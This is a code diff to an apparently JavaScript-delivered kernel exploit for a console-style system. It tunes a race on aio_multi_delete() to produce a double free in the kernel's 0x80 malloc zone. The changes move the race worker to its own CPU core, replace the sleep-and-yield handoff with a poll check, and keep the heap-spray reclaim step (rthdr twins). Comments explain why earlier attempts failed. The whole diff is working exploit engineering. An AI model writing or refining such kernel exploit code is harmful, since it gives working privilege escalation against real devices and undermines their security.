@@ -135,9 +135,9 @@ async function spawn_race_worker(aio_ids_addr, outs_addr) {
   // aio_multi_delete():
   //   main writes gate  -> worker leaves its blocking read
   //   worker writes ack -> worker is about to enter aio_multi_delete()
-  // both threads are pinned to core 7, so after the ack write the worker
-  // keeps the CPU until it blocks. main only wakes when the worker sleeps
-  // in soclose() (or after the delete has already returned).
+  // The worker is pinned to WORKER_CORE, so once it acks it keeps running into
+  // the syscall while main is already awake on MAIN_CORE. The two deletes then
+  // overlap inside the kernel, which is the double free.
   race_gate = make_pipe();
   race_ack = make_pipe();
   logger.debug(`race gate: ${race_gate}, ack: ${race_ack}`);
@@ -151,8 +151,19 @@ async function spawn_race_worker(aio_ids_addr, outs_addr) {
     `() => {
       importScripts('kernel.js');
 
-      pin_to_core(MAIN_CORE);
+      let worker_core = ${WORKER_CORE};
+
+      try {
+        pin_to_core(worker_core);
+      } catch (e) {
+        worker_core = ${MAIN_CORE};
+        logger.debug('worker core ${WORKER_CORE} unavailable, using ' + worker_core);
+        pin_to_core(worker_core);
+      }
+
       set_rtprio(RTP);
+
+      logger.debug('worker core: ' + worker_core);
 
       fn.aio_multi_delete = new NativeFunction(0x296, 'number');
 
@@ -442,14 +453,10 @@ function init() {
 
   pin_to_core(MAIN_CORE);
 
-  // Intentionally do NOT raise the main thread to realtime priority. The race
-  // worker is pinned to the same core at RTP; if main were equal priority it
-  // could preempt the worker *inside* aio_multi_delete() after the entry slot
-  // has been NULLed but before the syscall writes race_out[1]. race_out[1]
-  // would still read 0xffffffff, so the poll guard would pass and
-  // aio_multi_poll() would NULL-deref -> kernel panic at 'mark poll-pre'.
-  // With main at default priority the RT worker always runs to completion or
-  // blocks in soclose() before main is scheduled again, so the poll is safe.
+  // Main runs on MAIN_CORE at default priority; the race worker runs on
+  // WORKER_CORE at realtime priority. They must be on different cores: the
+  // double free only happens when both aio_multi_delete() calls are inside the
+  // kernel together, and two threads on one core can never overlap.
 
   // Prepare spray/leak rthdr0
   spray_rthdr0_addr = mem.alloc(0x100);
@@ -823,63 +830,35 @@ async function double_free_reqs2() {
     const gate_ret = fn.write.invoke(race_gate[1], one_addr, 1);
     const ack_ret = fn.read.invoke(race_ack[0], one_addr, 1);
 
-    if (verbose) {
-      logger.debug('worker handoff: acked');
-    }
-
     if (gate_ret.eq(-1) || ack_ret.eq(-1)) {
       throw new SyscallError('Unable to hand off to race worker !!');
     }
 
-    if (fn.sched_yield.invoke() === -1) {
-      throw new SyscallError('Unable to yield scheduler !!');
-    }
-
-    // Both threads share core 7. This sleep hands the core to the worker so it
-    // can enter aio_multi_delete() and park inside soclose() waiting for the
-    // linger drain of the filled send queue.
+    // The worker acked from the instruction right before aio_multi_delete()
+    // and runs on its own core, so it is already inside the syscall. Do NOT
+    // sleep, yield or log between the ack and the delete. A synchronous log
+    // POST costs enough milliseconds for the worker's 1 s linger wait to
+    // finish first, which is exactly what produced main 0x80020003 (ESRCH) /
+    // worker 0x0 on every attempt.
     //
-    // Never suspend the worker here. aio_multi_delete() still owns the batch
-    // lock while the socket close runs, so a suspended worker blocks the
-    // second delete on that lock forever: the previous run hung immediately
-    // after 'main delete: enter'. Letting the worker sleep in linger instead
-    // leaves the batch lock free for the main thread.
-    if (verbose) {
-      logger.debug('settle: nanosleep 2 ms');
-    }
+    // Poll once to make sure the request is still resolvable. While the worker
+    // is parked in soclose() the request is still live, so poll returns its
+    // state. ESRCH means the worker already removed it and this attempt is lost.
+    poll_out[0] = 0xffffffff;
+    fn.aio_multi_poll.invoke(which_id_addr, 1, poll_out.buffer.data());
 
-    nsleep(2000000);
+    let won_race_this = poll_out[0] !== SCE_KERNEL_ERROR_ESRCH;
+    let main_ms = -1;
 
-    if (verbose) {
-      logger.debug('settle: done');
-    }
-
-    // The worker writes race_out[1] only after aio_multi_delete() returns, so
-    // while it is still 0xffffffff the worker is parked inside soclose() and
-    // the request is still resolvable: exactly the window the second delete
-    // needs.
-    const worker_inside = race_out[1] === 0xffffffff;
-
-    let won_race_this = false;
-
-    if (worker_inside) {
-      // PANIC: double free on the 0x80 malloc zone. important kernel data may
-      // alias
-      if (verbose) {
-        logger.debug('worker inside delete: true; main delete: enter');
-        logger.sync('mark main-delete-enter');
-      }
-
+    if (won_race_this) {
+      // PANIC: double free on the 0x80 malloc zone if the window is hit.
+      const t_main = performance.now();
       fn.aio_multi_delete.invoke(which_id_addr, 1, race_out_addr);
+      main_ms = performance.now() - t_main;
+    }
 
-      if (verbose) {
-        logger.debug('main delete: returned');
-        logger.sync('mark main-delete-returned');
-      }
-
-      won_race_this = true;
-    } else if (verbose) {
-      logger.debug(`worker already left delete: 0x${(race_out[1] >>> 0).toString(16)}`);
+    if (verbose) {
+      logger.debug(`worker acked; main poll 0x${(poll_out[0] >>> 0).toString(16)}; main delete ${won_race_this ? main_ms.toFixed(1) + ' ms' : 'skipped'}`);
     }
 
     await race_task;
@@ -900,9 +879,7 @@ async function double_free_reqs2() {
 
         // RESTORE: double freed memory has been reclaimed with harmless data
         // PANIC: 0x80 malloc zone pointers aliased
-        logger.sync('mark reclaim-enter');
         find_rthdr_twins();
-        logger.sync('mark reclaim-done');
 
         logger.info(`Found rthdr twins: ${rthdr_twins} !!`);
 
